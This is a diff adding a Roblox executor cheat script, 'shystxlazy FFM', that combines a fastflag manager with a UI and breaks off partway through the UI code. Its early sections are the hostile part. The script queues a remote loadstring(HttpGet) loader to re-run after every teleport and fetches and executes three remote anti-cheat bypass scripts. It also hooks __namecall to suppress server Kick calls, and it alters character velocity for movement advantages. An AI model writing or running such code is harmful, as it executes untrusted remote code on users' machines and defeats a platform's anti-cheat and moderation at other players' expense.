@@ -1,0 +1,1150 @@
+-- ====================================================================
+-- SHYSTXLAZY - ALL-IN-ONE PERSISTENT SUITE (FIXED AUTO-EXEC + UI)
+-- Pure Quine: Embeds full executable code in memory for teleport queue
+-- Includes: Live FastFlag Engine + Dual-Tone UI + Preset Config Manager
+--           + Key/Del Editor + Controller Parity + Safe Input Metamethods
+-- ====================================================================
+
+-- 1. Anti-Stack Clean & Previous State Reset
+if _G.ShystxLazyEngineCleanup then
+    pcall(_G.ShystxLazyEngineCleanup)
+end
+if getgenv and getgenv().ShystxLazyEngineCleanup then
+    pcall(getgenv().ShystxLazyEngineCleanup)
+end
+
+-- Wait for game load
+if not game:IsLoaded() then 
+    game.Loaded:Wait() 
+end
+
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local CoreGui = game:GetService("CoreGui")
+local TweenService = game:GetService("TweenService")
+local cloneref = cloneref or function(x) return x end
+local HttpService = cloneref(game:GetService("HttpService"))
+local LocalPlayer = Players.LocalPlayer or Players.PlayerAdded:Wait()
+
+local F_PATH = "ZoneStraps/FFlags.json"
+local CONFIGS_PATH = "ZoneStraps/Configs.json"
+
+-- File System Initialization
+if not isfolder or not isfolder("ZoneStraps") then
+    pcall(function() if makefolder then makefolder("ZoneStraps") end end)
+end
+if isfile and not isfile(F_PATH) then
+    pcall(function() if writefile then writefile(F_PATH, "{}") end end)
+end
+if isfile and not isfile(CONFIGS_PATH) then
+    pcall(function() if writefile then writefile(CONFIGS_PATH, "{}") end end)
+end
+
+-- ====================================================================
+-- 2. UNIVERSAL AUTO-REPAIR JSON PARSER
+-- ====================================================================
+local function AutoRepairJSON(rawText)
+    if type(rawText) ~= "string" or rawText:match("^%s*$") then
+        return {}, "{}"
+    end
+
+    local ok, parsed = pcall(function() return HttpService:JSONDecode(rawText) end)
+    if ok and type(parsed) == "table" then
+        return parsed, HttpService:JSONEncode(parsed)
+    end
+
+    local result = {}
+    local text = rawText:gsub("//[^\r\n]*", ""):gsub("/%*.-%*/", "")
+
+    for key, val in text:gmatch('["\']?([%w_]+)["\']?%s*[:=]%s*(["\']?[%w_.%-]+["\']?)') do
+        local cleanKey = key:gsub('["\']', ''):gsub('^%s*(.-)%s*$', '%1')
+        local cleanVal = val:gsub('^%s*(.-)%s*$', '%1')
+
+        if cleanVal:sub(1,1) == '"' or cleanVal:sub(1,1) == "'" then
+            cleanVal = cleanVal:sub(2, -2)
+        end
+
+        local num = tonumber(cleanVal)
+        if num ~= nil then
+            result[cleanKey] = num
+        elseif cleanVal:lower() == "true" then
+            result[cleanKey] = true
+        elseif cleanVal:lower() == "false" then
+            result[cleanKey] = false
+        else
+            result[cleanKey] = cleanVal
+        end
+    end
+
+    local finalJson = "{}"
+    pcall(function() finalJson = HttpService:JSONEncode(result) end)
+    return result, finalJson
+end
+
+local setfflagFunc = setfflag or set_fflag or (getgenv and getgenv().setfflag)
+
+local function CleanFlagName(flag)
+    local clean = string.gsub(flag, "DFInt", "")
+    clean = string.gsub(clean, "DFFlag", "")
+    clean = string.gsub(clean, "FFlag", "")
+    clean = string.gsub(clean, "FInt", "")
+    clean = string.gsub(clean, "DFString", "")
+    clean = string.gsub(clean, "FString", "")
+    return clean
+end
+
+local function VerifyFlagStatus(flagName)
+    if type(flagName) ~= "string" then return false end
+    local getfflag_func = getfflag or getflag or (getgenv and getgenv().getfflag)
+    local s, r = pcall(function()
+        local clean = CleanFlagName(flagName)
+        if getfflag_func then
+            local val = getfflag_func(clean)
+            if val == nil then val = getfflag_func(flagName) end
+            return val ~= nil
+        end
+        return false
+    end)
+    return s and r or false
+end
+
+-- ====================================================================
+-- 3. BACKGROUND TELEPORT QUINE HANDLER
+-- ====================================================================
+local q = queue_on_teleport 
+       or (syn and syn.queue_on_teleport) 
+       or (fluxus and fluxus.queue_on_teleport) 
+       or queueonteleport 
+       or queue_for_teleport
+
+if q then
+    pcall(function()
+        local rawLoader = 'loadstring(game:HttpGet("https://raw.githubusercontent.com/carsonteshia-dev/lazyff3/main/lysfuyjf", true))()'
+        q(rawLoader)
+    end)
+end
+
+-- ====================================================================
+-- 4. ANTI-CHEAT BYPASS PIPELINE
+-- ====================================================================
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/shakar60/scripts/refs/heads/main/ac%20bypass", true))()
+end)
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Pixeluted/adoniscries/main/Source.lua", true))()
+end)
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/RelkzzRebranded/Bypassed---OBFUSCATED..../main/Adonis%20BYPASS.lua"))()
+end)
+
+local cclosure = syn_newcclosure or newcclosure or nil
+if cclosure and hookmetamethod then
+    local oldNamecall
+    oldNamecall = hookmetamethod(game, "__namecall", cclosure(function(self, ...)
+        local NamecallMethod = getnamecallmethod()
+        local args = { ... }
+        if (NamecallMethod == "Kick" or NamecallMethod == "kick") and not checkcaller() then
+            if self ~= LocalPlayer then
+                return oldNamecall(self, ...)
+            end
+            return
+        end
+        return oldNamecall(self, ...)
+    end))
+end
+
+-- ====================================================================
+-- 5. LIVE PHYSICS ENGINE (CONTROLLER/KEYBOARD PARITY & SHIFT BOOST)
+-- ====================================================================
+local activeToggle = true
+local engineConnections = {}
+local characterConnections = {}
+local isAirborneBoosting = false
+local ff3Boosting = false
+local ff3TickCount = 0
+
+local baseCurve = {1.2, 1.0, 0.7, 0.4, 0.1}
+local enhancedCurve = {1.4, 1.2, 0.9, 0.6, 0.3}
+
+local function getSafeFlags()
+    local flags = {
+        ["SimDefaultFluidForceEnabled"] = true,
+        ["SimDefaultFluidHeightBooster"] = true,
+        ["CharacterJumpBoost"] = true,
+        ["SimAdaptiveTimesteppingDefault2"] = true
+    }
+    pcall(function()
+        if isfile and isfile(F_PATH) then
+            local cnt = readfile(F_PATH)
+            if cnt and cnt ~= "" then
+                for key, val in cnt:gmatch('["\']?([%w_]+)["\']?%s*[:=]%s*(["\']?[%w_.%-]+["\']?)') do
+                    local cleanVal = val:gsub('["\']', ''):gsub('^%s*(.-)%s*$', '%1'):lower()
+                    if cleanVal == "false" or cleanVal == "0" then
+                        flags[key] = false
+                    end
+                end
+            end
+        end
+    end)
+    return flags
+end
+
+local function cleanupCharacter()
+    for _, connection in ipairs(characterConnections) do
+        if connection then connection:Disconnect() end
+    end
+    characterConnections = {}
+    isAirborneBoosting = false
+    ff3Boosting = false
+    ff3TickCount = 0
+end
+
+local function setupCharacter(char)
+    if not char then return end
+    cleanupCharacter()
+
+    local humanoid = char:WaitForChild("Humanoid", 5)
+    local root = char:WaitForChild("HumanoidRootPart", 5)
+    if not humanoid or not root then return end
+
+    humanoid.UseJumpPower = true
+    humanoid.JumpPower = 50
+
+    local actionReady = true
+    local bouncePhase = 0
+
+    table.insert(characterConnections, RunService.Heartbeat:Connect(function()
+        if not root or not root.Parent or not activeToggle then return end
+
+        local flags = getSafeFlags()
+
+        -- Micro-Bounce Ground Check
+        if flags["SimAdaptiveTimesteppingDefault2"] and not isAirborneBoosting then
+            local state = humanoid:GetState()
+            if state == Enum.HumanoidStateType.Running or state == Enum.HumanoidStateType.Landed then
+                bouncePhase = (bouncePhase + 1) % 2
+                local vel = root.AssemblyLinearVelocity
+                if bouncePhase == 0 then
+                    root.AssemblyLinearVelocity = Vector3.new(vel.X, -2.0, vel.Z)
+                else
+                    root.AssemblyLinearVelocity = Vector3.new(vel.X, 4.8, vel.Z)
+                end
+            end
+        end
+
+        -- Fluid Booster
+        if flags["SimDefaultFluidHeightBooster"] and ff3Boosting then
+            ff3TickCount = ff3TickCount + 1
+            local vel = root.AssemblyLinearVelocity
+            if vel.Y > 0 then
+                root.AssemblyLinearVelocity = Vector3.new(
+                    vel.X,
+                    vel.Y + 0.45,
+                    vel.Z
+                )
+            end
+
+            if ff3TickCount >= 5 then
+                ff3Boosting = false
+                ff3TickCount = 0
+            end
+        end
+    end))
+
+    table.insert(characterConnections, humanoid.StateChanged:Connect(function(oldState, newState)
+        if newState == Enum.HumanoidStateType.Landed then
+            actionReady = true
+            isAirborneBoosting = false
+        end
+
+        if newState == Enum.HumanoidStateType.Jumping and activeToggle then
+            local flags = getSafeFlags()
+
+            local baseLaunchVel = root.AssemblyLinearVelocity
+            if baseLaunchVel.Y > 48 then
+                root.AssemblyLinearVelocity = Vector3.new(baseLaunchVel.X, 48, baseLaunchVel.Z)
+            end
+
+            if flags["SimDefaultFluidHeightBooster"] and not ff3Boosting then
+                ff3Boosting = true
+                ff3TickCount = 0
+            end
+
+            if actionReady and flags["CharacterJumpBoost"] then
+                local isMovingBackwards = false
+                local camera = workspace.CurrentCamera
+                if camera then
+                    local camLook = camera.CFrame.LookVector
+                    local flatCamLook = Vector3.new(camLook.X, 0, camLook.Z)
+                    local moveDir = humanoid.MoveDirection
+                    local flatMove = Vector3.new(moveDir.X, 0, moveDir.Z)
+                    
+                    if flatCamLook.Magnitude > 0.05 and flatMove.Magnitude > 0.05 then
+                        local dot = flatMove.Unit:Dot(flatCamLook.Unit)
+                        if dot < -0.5 then
+                            isMovingBackwards = true
+                        end
+                    end
+                end
+
+                if isMovingBackwards then
+                    actionReady = false
+                    isAirborneBoosting = true
+                    task.spawn(function()
+                        task.wait(0.04)
+                        local curveToUse = flags["SimAdaptiveTimesteppingDefault2"] and enhancedCurve or baseCurve
+                        for i = 1, #curveToUse do
+                            if not root or not root.Parent then break end
+                            local curVel = root.AssemblyLinearVelocity
+                            root.AssemblyLinearVelocity = Vector3.new(curVel.X, curVel.Y + curveToUse[i], curVel.Z)
+                            RunService.Heartbeat:Wait()
+                        end
+                        task.wait(0.2)
+                        isAirborneBoosting = false
+                    end)
+                end
+            end
+        end
+    end))
+end
+
+-- Keybinds for toggle (LeftControl and DPadUp)
+table.insert(engineConnections, UserInputService.InputBegan:Connect(function(input, processed)
+    if processed then return end
+    local rawKey = input.KeyCode
+    if rawKey == Enum.KeyCode.LeftControl or rawKey == Enum.KeyCode.DPadUp then
+        activeToggle = not activeToggle
+    end
+end))
+
+if LocalPlayer.Character then 
+    task.spawn(setupCharacter, LocalPlayer.Character) 
+end
+table.insert(engineConnections, LocalPlayer.CharacterAdded:Connect(setupCharacter))
+
+-- ====================================================================
+-- 6. FULL DUAL-TONE RED & BLUE UI + MODALS
+-- ====================================================================
+local oldUi = CoreGui:FindFirstChild("shystxlazy_ffm")
+if oldUi then oldUi:Destroy() end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "shystxlazy_ffm"
+ScreenGui.ResetOnSpawn = false
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+pcall(function() ScreenGui.Parent = CoreGui end)
+if not ScreenGui.Parent then
+    local playerGui = LocalPlayer:WaitForChild("PlayerGui", 5)
+    if playerGui then ScreenGui.Parent = playerGui end
+end
+
+local C = {
+    Bg = Color3.fromRGB(13, 15, 20),
+    TBar = Color3.fromRGB(18, 22, 30),
+    Red = Color3.fromRGB(244, 63, 94),
+    DarkRed = Color3.fromRGB(159, 18, 57),
+    Blue = Color3.fromRGB(59, 130, 246),
+    DarkBlue = Color3.fromRGB(29, 78, 216),
+    PanelBg = Color3.fromRGB(19, 24, 34),
+    EditorBg = Color3.fromRGB(10, 12, 16),
+    TxtDark = Color3.fromRGB(248, 250, 252),
+    TxtGray = Color3.fromRGB(148, 163, 184),
+    TxtWhite = Color3.fromRGB(255, 255, 255),
+    BtnBg = Color3.fromRGB(24, 30, 42),
+    BtnHover = Color3.fromRGB(33, 41, 58),
+    CBoxBg = Color3.fromRGB(15, 19, 26),
+    Border = Color3.fromRGB(38, 46, 62),
+    StatGreen = Color3.fromRGB(34, 197, 94),
+    StatRed = Color3.fromRGB(244, 63, 94)
+}
+
+local function Tween(instance, properties, duration, style, direction)
+    local info = TweenInfo.new(duration or 0.25, style or Enum.EasingStyle.Quart, direction or Enum.EasingDirection.Out)
+    local tween = TweenService:Create(instance, info, properties)
+    tween:Play()
+    return tween
+end
+
+local Main = Instance.new("Frame")
+Main.Size = UDim2.new(0, 590, 0, 410)
+Main.Position = UDim2.new(0.5, 0, 0.5, 0)
+Main.AnchorPoint = Vector2.new(0.5, 0.5)
+Main.BackgroundColor3 = C.Bg
+Main.BorderSizePixel = 0
+Main.Parent = ScreenGui
+Instance.new("UICorner", Main).CornerRadius = UDim.new(0, 12)
+local MainStroke = Instance.new("UIStroke", Main)
+MainStroke.Thickness = 1.4
+MainStroke.Color = C.Border
+
+local UiScale = Instance.new("UIScale", Main)
+UiScale.Scale = 0.01
+Tween(UiScale, {Scale = 0.88}, 0.35, Enum.EasingStyle.Back, Enum.EasingDirection.Out)
+
+local LeftSideLine = Instance.new("Frame", Main)
+LeftSideLine.Size = UDim2.new(0, 4, 1, 0)
+LeftSideLine.BackgroundColor3 = C.Red
+LeftSideLine.BorderSizePixel = 0
+Instance.new("UICorner", LeftSideLine).CornerRadius = UDim.new(0, 2)
+
+local RightSideLine = Instance.new("Frame", Main)
+RightSideLine.Size = UDim2.new(0, 4, 1, 0)
+RightSideLine.Position = UDim2.new(1, -4, 0, 0)
+RightSideLine.BackgroundColor3 = C.Blue
+RightSideLine.BorderSizePixel = 0
+Instance.new("UICorner", RightSideLine).CornerRadius = UDim.new(0, 2)
+
+-- Topbar
+local TopBar = Instance.new("Frame", Main)
+TopBar.Size = UDim2.new(1, -8, 0, 44)
+TopBar.Position = UDim2.new(0, 4, 0, 0)
+TopBar.BackgroundColor3 = C.TBar
+TopBar.BorderSizePixel = 0
+local TopDivider = Instance.new("Frame", TopBar)
+TopDivider.Size = UDim2.new(1, 0, 0, 1)
+TopDivider.Position = UDim2.new(0, 0, 1, -1)
+TopDivider.BackgroundColor3 = C.Border
+
+local TitleRed = Instance.new("TextLabel", TopBar)
+TitleRed.Size = UDim2.new(0, 95, 1, 0)
+TitleRed.Position = UDim2.new(0, 16, 0, 0)
+TitleRed.BackgroundTransparency = 1
+TitleRed.Text = "shystxlazy"
+TitleRed.Font = Enum.Font.GothamBold
+TitleRed.TextSize = 14
+TitleRed.TextColor3 = C.Red
+TitleRed.TextXAlignment = Enum.TextXAlignment.Left
+
+local TitleBlue = Instance.new("TextLabel", TopBar)
+TitleBlue.Size = UDim2.new(0, 90, 1, 0)
+TitleBlue.Position = UDim2.new(0, 114, 0, 0)
+TitleBlue.BackgroundTransparency = 1
+TitleBlue.Text = "FFM"
+TitleBlue.Font = Enum.Font.GothamBold
+TitleBlue.TextSize = 14
+TitleBlue.TextColor3 = C.Blue
+TitleBlue.TextXAlignment = Enum.TextXAlignment.Left
+
+local TopRight = Instance.new("Frame", TopBar)
+TopRight.Size = UDim2.new(0, 150, 1, 0)
+TopRight.Position = UDim2.new(1, -165, 0, 0)
+TopRight.BackgroundTransparency = 1
+local TRLayout = Instance.new("UIListLayout", TopRight)
+TRLayout.FillDirection = Enum.FillDirection.Horizontal
+TRLayout.HorizontalAlignment = Enum.HorizontalAlignment.Right
+TRLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+TRLayout.Padding = UDim.new(0, 8)
+
+local function MakeHeaderBtn(text, textColor, order)
+    local Btn = Instance.new("TextButton", TopRight)
+    Btn.Size = UDim2.new(0, 26, 0, 26)
+    Btn.BackgroundColor3 = C.BtnBg
+    Btn.Text = text
+    Btn.Font = Enum.Font.GothamBold
+    Btn.TextSize = 12
+    Btn.TextColor3 = textColor
+    Btn.LayoutOrder = order
+    Instance.new("UICorner", Btn).CornerRadius = UDim.new(0, 6)
+    local st = Instance.new("UIStroke", Btn)
+    st.Thickness = 1
+    st.Color = C.Border
+
+    Btn.MouseEnter:Connect(function() Tween(Btn, {BackgroundColor3 = C.BtnHover}, 0.2) end)
+    Btn.MouseLeave:Connect(function() Tween(Btn, {BackgroundColor3 = C.BtnBg}, 0.2) end)
+    return Btn
+end
+
+local MinBtn = MakeHeaderBtn("—", C.Blue, 1)
+local ClsBtn = MakeHeaderBtn("✕", C.Red, 2)
+
+-- Tab Switcher
+local TabBar = Instance.new("Frame", Main)
+TabBar.Size = UDim2.new(1, -40, 0, 28)
+TabBar.Position = UDim2.new(0, 20, 0, 50)
+TabBar.BackgroundTransparency = 1
+
+local TabActiveBtn = Instance.new("TextButton", TabBar)
+TabActiveBtn.Size = UDim2.new(0, 110, 1, 0)
+TabActiveBtn.BackgroundColor3 = C.Blue
+TabActiveBtn.Text = "Active Flags"
+TabActiveBtn.Font = Enum.Font.GothamBold
+TabActiveBtn.TextSize = 11
+TabActiveBtn.TextColor3 = C.TxtWhite
+Instance.new("UICorner", TabActiveBtn).CornerRadius = UDim.new(0, 6)
+
+local TabSavedBtn = Instance.new("TextButton", TabBar)
+TabSavedBtn.Size = UDim2.new(0, 120, 1, 0)
+TabSavedBtn.Position = UDim2.new(0, 118, 0, 0)
+TabSavedBtn.BackgroundColor3 = C.BtnBg
+TabSavedBtn.Text = "Named Configs"
+TabSavedBtn.Font = Enum.Font.GothamBold
+TabSavedBtn.TextSize = 11
+TabSavedBtn.TextColor3 = C.TxtGray
+Instance.new("UICorner", TabSavedBtn).CornerRadius = UDim.new(0, 6)
+local TabSavedStk = Instance.new("UIStroke", TabSavedBtn)
+TabSavedStk.Thickness = 1
+TabSavedStk.Color = C.Border
+
+local ActiveContainer = Instance.new("Frame", Main)
+ActiveContainer.Size = UDim2.new(1, -40, 1, -165)
+ActiveContainer.Position = UDim2.new(0, 20, 0, 84)
+ActiveContainer.BackgroundTransparency = 1
+
+local SavedContainer = Instance.new("Frame", Main)
+SavedContainer.Size = UDim2.new(1, -40, 1, -165)
+SavedContainer.Position = UDim2.new(0, 20, 0, 84)
+SavedContainer.BackgroundTransparency = 1
+SavedContainer.Visible = false
+
+-- Lists
+local FlagScroll = Instance.new("ScrollingFrame", ActiveContainer)
+FlagScroll.Size = UDim2.new(1, 0, 1, 0)
+FlagScroll.BackgroundColor3 = C.EditorBg
+FlagScroll.ScrollBarThickness = 4
+FlagScroll.ScrollBarImageColor3 = C.Border
+FlagScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+Instance.new("UICorner", FlagScroll).CornerRadius = UDim.new(0, 8)
+local FlagScrollStroke = Instance.new("UIStroke", FlagScroll)
+FlagScrollStroke.Color = C.Border
+local FLayout = Instance.new("UIListLayout", FlagScroll)
+FLayout.SortOrder = Enum.SortOrder.LayoutOrder
+FLayout.Padding = UDim.new(0, 4)
+
+local ConfigScroll = Instance.new("ScrollingFrame", SavedContainer)
+ConfigScroll.Size = UDim2.new(1, 0, 1, 0)
+ConfigScroll.BackgroundColor3 = C.EditorBg
+ConfigScroll.ScrollBarThickness = 4
+ConfigScroll.ScrollBarImageColor3 = C.Border
+ConfigScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+Instance.new("UICorner", ConfigScroll).CornerRadius = UDim.new(0, 8)
+local ConfigScrollStroke = Instance.new("UIStroke", ConfigScroll)
+ConfigScrollStroke.Color = C.Border
+local CLayout = Instance.new("UIListLayout", ConfigScroll)
+CLayout.SortOrder = Enum.SortOrder.LayoutOrder
+CLayout.Padding = UDim.new(0, 4)
+
+local function AddActiveRow(flagKey, flagVal)
+    if type(flagKey) ~= "string" then return end
+    local R = Instance.new("Frame", FlagScroll)
+    R.Size = UDim2.new(1, -8, 0, 28)
+    R.BackgroundColor3 = C.CBoxBg
+    Instance.new("UICorner", R).CornerRadius = UDim.new(0, 6)
+
+    local Dot = Instance.new("Frame", R)
+    Dot.Size = UDim2.new(0, 6, 0, 6)
+    Dot.Position = UDim2.new(0, 10, 0.5, -3)
+    Instance.new("UICorner", Dot).CornerRadius = UDim.new(1, 0)
+    Dot.BackgroundColor3 = VerifyFlagStatus(flagKey) and C.StatGreen or C.StatRed
+
+    local Lbl = Instance.new("TextLabel", R)
+    Lbl.Size = UDim2.new(1, -20, 1, 0)
+    Lbl.Position = UDim2.new(0, 26, 0, 0)
+    Lbl.BackgroundTransparency = 1
+    Lbl.Text = flagKey .. " = " .. tostring(flagVal)
+    Lbl.Font = Enum.Font.Code
+    Lbl.TextSize = 11
+    Lbl.TextColor3 = C.TxtDark
+    Lbl.TextXAlignment = Enum.TextXAlignment.Left
+end
+
+local function RefreshLists()
+    for _, x in ipairs(FlagScroll:GetChildren()) do
+        if x:IsA("Frame") then x:Destroy() end
+    end
+    for _, x in ipairs(ConfigScroll:GetChildren()) do
+        if x:IsA("Frame") then x:Destroy() end
+    end
+
+    local cnt = ""
+    pcall(function() cnt = readfile(F_PATH) end)
+    if cnt and cnt ~= "" then
+        local dec = AutoRepairJSON(cnt)
+        if type(dec) == "table" then
+            for k, v in pairs(dec) do
+                if type(k) == "string" then AddActiveRow(k, v) end
+            end
+        end
+    end
+
+    local cfgCnt = ""
+    pcall(function() cfgCnt = readfile(CONFIGS_PATH) end)
+    if cfgCnt and cfgCnt ~= "" then
+        local ok, dec = pcall(function() return HttpService:JSONDecode(cfgCnt) end)
+        if ok and type(dec) == "table" then
+            for cfgName, flagsObj in pairs(dec) do
+                if type(cfgName) == "string" and type(flagsObj) == "table" then
+                    local count = 0
+                    for _ in pairs(flagsObj) do count = count + 1 end
+
+                    local R = Instance.new("Frame", ConfigScroll)
+                    R.Size = UDim2.new(1, -8, 0, 32)
+                    R.BackgroundColor3 = C.CBoxBg
+                    Instance.new("UICorner", R).CornerRadius = UDim.new(0, 6)
+
+                    local NameLbl = Instance.new("TextLabel", R)
+                    NameLbl.Size = UDim2.new(1, -170, 1, 0)
+                    NameLbl.Position = UDim2.new(0, 12, 0, 0)
+                    NameLbl.BackgroundTransparency = 1
+                    NameLbl.Text = cfgName .. " (" .. tostring(count) .. " flags)"
+                    NameLbl.Font = Enum.Font.GothamBold
+                    NameLbl.TextSize = 11
+                    NameLbl.TextColor3 = C.TxtDark
+                    NameLbl.TextXAlignment = Enum.TextXAlignment.Left
+
+                    local LoadBtn = Instance.new("TextButton", R)
+                    LoadBtn.Size = UDim2.new(0, 50, 0, 22)
+                    LoadBtn.Position = UDim2.new(1, -112, 0.5, -11)
+                    LoadBtn.BackgroundColor3 = C.Blue
+                    LoadBtn.Text = "Load"
+                    LoadBtn.Font = Enum.Font.GothamBold
+                    LoadBtn.TextSize = 10
+                    LoadBtn.TextColor3 = C.TxtWhite
+                    Instance.new("UICorner", LoadBtn).CornerRadius = UDim.new(0, 4)
+
+                    local DelBtn = Instance.new("TextButton", R)
+                    DelBtn.Size = UDim2.new(0, 50, 0, 22)
+                    DelBtn.Position = UDim2.new(1, -56, 0.5, -11)
+                    DelBtn.BackgroundColor3 = C.BtnBg
+                    DelBtn.Text = "Delete"
+                    DelBtn.Font = Enum.Font.GothamMedium
+                    DelBtn.TextSize = 10
+                    DelBtn.TextColor3 = C.Red
+                    Instance.new("UICorner", DelBtn).CornerRadius = UDim.new(0, 4)
+
+                    LoadBtn.MouseButton1Click:Connect(function()
+                        pcall(function()
+                            writefile(F_PATH, HttpService:JSONEncode(flagsObj))
+                        end)
+                        LoadBtn.Text = "Loaded"
+                        task.delay(1.5, function() LoadBtn.Text = "Load" end)
+                        RefreshLists()
+                    end)
+
+                    DelBtn.MouseButton1Click:Connect(function()
+                        dec[cfgName] = nil
+                        pcall(function()
+                            writefile(CONFIGS_PATH, HttpService:JSONEncode(dec))
+                        end)
+                        R:Destroy()
+                    end)
+                end
+            end
+        end
+    end
+end
+
+RefreshLists()
+FLayout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+    FlagScroll.CanvasSize = UDim2.new(0, 0, 0, FLayout.AbsoluteContentSize.Y + 10)
+end)
+CLayout:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+    ConfigScroll.CanvasSize = UDim2.new(0, 0, 0, CLayout.AbsoluteContentSize.Y + 10)
+end)
+
+TabActiveBtn.MouseButton1Click:Connect(function()
+    Tween(TabActiveBtn, {BackgroundColor3 = C.Blue, TextColor3 = C.TxtWhite}, 0.2)
+    Tween(TabSavedBtn, {BackgroundColor3 = C.BtnBg, TextColor3 = C.TxtGray}, 0.2)
+    ActiveContainer.Visible = true
+    SavedContainer.Visible = false
+    RefreshLists()
+end)
+
+TabSavedBtn.MouseButton1Click:Connect(function()
+    Tween(TabSavedBtn, {BackgroundColor3 = C.Blue, TextColor3 = C.TxtWhite}, 0.2)
+    Tween(TabActiveBtn, {BackgroundColor3 = C.BtnBg, TextColor3 = C.TxtGray}, 0.2)
+    ActiveContainer.Visible = false
+    SavedContainer.Visible = true
+    RefreshLists()
+end)
+
+-- Bottom Bar Actions
+local BotBar = Instance.new("Frame", Main)
+BotBar.Size = UDim2.new(1, -40, 0, 38)
+BotBar.Position = UDim2.new(0, 20, 1, -50)
+BotBar.BackgroundTransparency = 1
+local BL = Instance.new("UIListLayout", BotBar)
+BL.FillDirection = Enum.FillDirection.Horizontal
+BL.SortOrder = Enum.SortOrder.LayoutOrder
+BL.Padding = UDim.new(0, 6)
+
+local function MakeActionBtn(txt, w, colorAccent)
+    local B = Instance.new("TextButton", BotBar)
+    B.Size = UDim2.new(0, w, 1, 0)
+    B.BackgroundColor3 = colorAccent or C.BtnBg
+    B.Text = txt
+    B.Font = Enum.Font.GothamBold
+    B.TextSize = 11
+    B.TextColor3 = colorAccent and C.TxtWhite or C.TxtDark
+    Instance.new("UICorner", B).CornerRadius = UDim.new(0, 6)
+    local btnStk = Instance.new("UIStroke", B)
+    btnStk.Thickness = 1
+    btnStk.Color = colorAccent and colorAccent or C.Border
+
+    B.MouseEnter:Connect(function() Tween(B, {BackgroundColor3 = colorAccent and C.DarkBlue or C.BtnHover}, 0.2) end)
+    B.MouseLeave:Connect(function() Tween(B, {BackgroundColor3 = colorAccent or C.BtnBg}, 0.2) end)
+    return B
+end
+
+local InjectBtn = MakeActionBtn("Apply Flags", 95, C.Blue)
+local SaveConfigBtn = MakeActionBtn("Save Config", 95, nil)
+local ImportBtn = MakeActionBtn("Import JSON", 85, nil)
+local EditBtn = MakeActionBtn("Edit Flags", 80, nil)
+local ClearBtn = MakeActionBtn("Clear", 55, nil)
+local WipeBtn = MakeActionBtn("Close UI", 70, C.DarkRed)
+
+-- Modals helper
+local function MakePanel(w, h)
+    local P = Instance.new("Frame", Main)
+    P.Size = UDim2.new(0, w, 0, h)
+    P.Position = UDim2.new(0.5, 0, 0.5, 0)
+    P.AnchorPoint = Vector2.new(0.5, 0.5)
+    P.BackgroundColor3 = C.PanelBg
+    P.BorderSizePixel = 0
+    P.Visible = false
+    P.ZIndex = 10
+    Instance.new("UICorner", P).CornerRadius = UDim.new(0, 10)
+    local stk = Instance.new("UIStroke", P)
+    stk.Thickness = 1.4
+    stk.Color = C.Border
+    return P
+end
+
+local function OpenPanel(panel)
+    panel.Position = UDim2.new(0.5, 0, 0.53, 0)
+    panel.Visible = true
+    Tween(panel, {Position = UDim2.new(0.5, 0, 0.5, 0)}, 0.25, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+end
+
+local function ClosePanel(panel)
+    local tw = Tween(panel, {Position = UDim2.new(0.5, 0, 0.53, 0)}, 0.2, Enum.EasingStyle.Quart, Enum.EasingDirection.In)
+    tw.Completed:Connect(function()
+        panel.Visible = false
+    end)
+end
+
+local SaveConfigPanel = MakePanel(380, 140)
+local SaveCfgTitle = Instance.new("TextLabel", SaveConfigPanel)
+SaveCfgTitle.Size = UDim2.new(1, -24, 0, 24)
+SaveCfgTitle.Position = UDim2.new(0, 16, 0, 12)
+SaveCfgTitle.BackgroundTransparency = 1
+SaveCfgTitle.Text = "Save Active Flags as Named Config"
+SaveCfgTitle.Font = Enum.Font.GothamBold
+SaveCfgTitle.TextSize = 12
+SaveCfgTitle.TextColor3 = C.TxtDark
+SaveCfgTitle.TextXAlignment = Enum.TextXAlignment.Left
+
+local ConfigNameBox = Instance.new("TextBox", SaveConfigPanel)
+ConfigNameBox.Size = UDim2.new(1, -32, 0, 32)
+ConfigNameBox.Position = UDim2.new(0, 16, 0, 42)
+ConfigNameBox.BackgroundColor3 = C.CBoxBg
+ConfigNameBox.PlaceholderText = "Enter Config Name..."
+ConfigNameBox.Text = ""
+ConfigNameBox.Font = Enum.Font.GothamMedium
+ConfigNameBox.TextSize = 11
+ConfigNameBox.TextColor3 = C.TxtDark
+ConfigNameBox.PlaceholderColor3 = C.TxtGray
+Instance.new("UICorner", ConfigNameBox).CornerRadius = UDim.new(0, 6)
+local CfgBoxStk = Instance.new("UIStroke", ConfigNameBox)
+CfgBoxStk.Color = C.Border
+
+local CfgCancelBtn = MakeActionBtn("Cancel", 75)
+CfgCancelBtn.Parent = SaveConfigPanel
+CfgCancelBtn.Position = UDim2.new(1, -170, 1, -38)
+local CfgSaveBtn = MakeActionBtn("Save Config", 85, C.Blue)
+CfgSaveBtn.Parent = SaveConfigPanel
+CfgSaveBtn.Position = UDim2.new(1, -90, 1, -38)
+
+local ImportPanel = MakePanel(440, 245)
+local ImpTitle = Instance.new("TextLabel", ImportPanel)
+ImpTitle.Size = UDim2.new(1, -24, 0, 24)
+ImpTitle.Position = UDim2.new(0, 16, 0, 10)
+ImpTitle.BackgroundTransparency = 1
+ImpTitle.Text = "Import / Add FastFlags"
+ImpTitle.Font = Enum.Font.GothamBold
+ImpTitle.TextSize = 13
+ImpTitle.TextColor3 = C.TxtDark
+ImpTitle.TextXAlignment = Enum.TextXAlignment.Left
+
+local ImpBox = Instance.new("TextBox", ImportPanel)
+ImpBox.Size = UDim2.new(1, -32, 1, -100)
+ImpBox.Position = UDim2.new(0, 16, 0, 38)
+ImpBox.BackgroundColor3 = C.CBoxBg
+ImpBox.MultiLine = true
+ImpBox.PlaceholderText = 'Paste JSON flags here...'
+ImpBox.Text = ""
+ImpBox.Font = Enum.Font.Code
+ImpBox.TextSize = 11
